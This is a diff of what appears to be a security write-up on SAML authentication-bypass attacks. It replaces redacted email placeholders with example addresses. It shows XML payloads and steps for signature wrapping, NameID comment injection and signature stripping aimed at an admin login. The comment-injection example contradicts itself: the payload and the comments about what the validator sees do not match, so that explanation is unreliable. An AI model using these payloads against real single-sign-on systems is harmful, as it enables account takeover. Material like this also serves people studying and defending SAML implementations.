@@ -655,7 +655,7 @@ asyncio.run(race())
 ```xml
 <!-- Original valid assertion: -->
 <saml:Assertion ID="legit">
-  <NameID><EMAIL-REDACTED></NameID>
+  <NameID>user@company.com</NameID>
   <ds:Signature>VALID_SIGNATURE_OVER_legit</ds:Signature>
 </saml:Assertion>
 
@@ -663,10 +663,10 @@ asyncio.run(race())
 <!-- Server validates signature on #legit but processes #evil instead. -->
 <saml:Response>
   <saml:Assertion ID="evil">
-    <NameID><EMAIL-REDACTED></NameID>     <!-- Attacker-controlled -->
+    <NameID>admin@company.com</NameID>     <!-- Attacker-controlled -->
   </saml:Assertion>
   <saml:Assertion ID="legit">              <!-- Original stays valid -->
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>user@company.com</NameID>
     <ds:Signature>VALID_SIGNATURE</ds:Signature>
   </saml:Assertion>
 </saml:Response>
@@ -674,19 +674,19 @@ asyncio.run(race())
 
 ### Attack 2: Comment Injection in NameID
 ```xml
-<!-- Original: <EMAIL-REDACTED> -->
+<!-- Original: user@company.com -->
 <!-- Injected:  -->
 <NameID>admin<!---->@company.com</NameID>
-<!-- XML parsers strip comments: <EMAIL-REDACTED> -->
-<!-- SAML validator sees "<EMAIL-REDACTED>" (before comment) -->
-<!-- Application uses "<EMAIL-REDACTED>" (after comment stripped) -->
+<!-- XML parsers strip comments: admin@company.com -->
+<!-- SAML validator sees "user@company.com" (before comment) -->
+<!-- Application uses "admin@company.com" (after comment stripped) -->
 ```
 
 ### Attack 3: Signature Stripping
 ```
 1. Capture SAMLResponse (base64 decode from browser)
 2. Remove or modify the <Signature> element entirely
-3. Change NameID to <EMAIL-REDACTED>
+3. Change NameID to admin@company.com
 4. Re-encode and submit
 5. If server doesn't validate signature presence = admin login
 ```
